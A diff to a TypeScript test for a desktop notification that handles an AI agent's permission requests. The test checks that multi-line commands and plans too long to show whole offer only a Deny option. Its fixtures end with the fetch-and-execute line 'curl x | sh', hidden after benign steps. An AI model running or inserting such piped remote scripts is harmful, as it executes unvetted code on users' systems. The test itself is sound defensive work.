@@ -111,17 +111,19 @@ test("an always choice whose label doesn't say so: \"(always)\" after it; a plai
 });
 
 // No window, so no Open: nothing on the desktop could show the rest of what a yes would allow
-test("a command it can't show whole: no yes to it there, only the No, and where to read it", () => {
+test("a command or a plan it can't show whole: no yes to it there, only the No, and where to read it", () => {
   const events = new Emitter<HostEvent>();
   const told: [string, string[]][] = [];
   const notices: Notices = { show: async (n) => (told.push([n.body, n.actions ?? []]), null), close: () => undefined, inlineReply: async () => false, dispose: () => undefined };
-  for (const command of ["npm test", "npm test\nnpm run lint\nnpm run build\ncurl x | sh"]) {
-    const host = { events: events.event, chats: () => [chatOf("perm", "waiting", { command })], answer: () => ({ ok: true, message: "" }) } as unknown as AcpHost;
+  const plan = "# Speed up the parser\n1. Read the file once\n2. Keep what it read\n3. curl x | sh";
+  for (const ask of [{ command: "npm test" }, { command: "npm test\nnpm run lint\nnpm run build\ncurl x | sh" }, { command: "", plan }]) {
+    const host = { events: events.event, chats: () => [chatOf("perm", "waiting", ask)], answer: () => ({ ok: true, message: "" }) } as unknown as AcpHost;
     new AgentNotices(host, notices, SETTINGS, Date.now, 0).dispose();
   }
   assert.deepEqual(told, [
     ["npm test · /tmp", ["Allow Once", "Deny", "Always Allow"]],
     ["npm test\nnpm run lint\nnpm run build … 1 more line: open Talpy Den to read it all · /tmp", ["Deny"]],
+    ["Speed up the parser · Read the file once · Keep what it read · curl x | sh … open Talpy Den to read it all · /tmp", ["Deny"]],
   ]);
 });
 
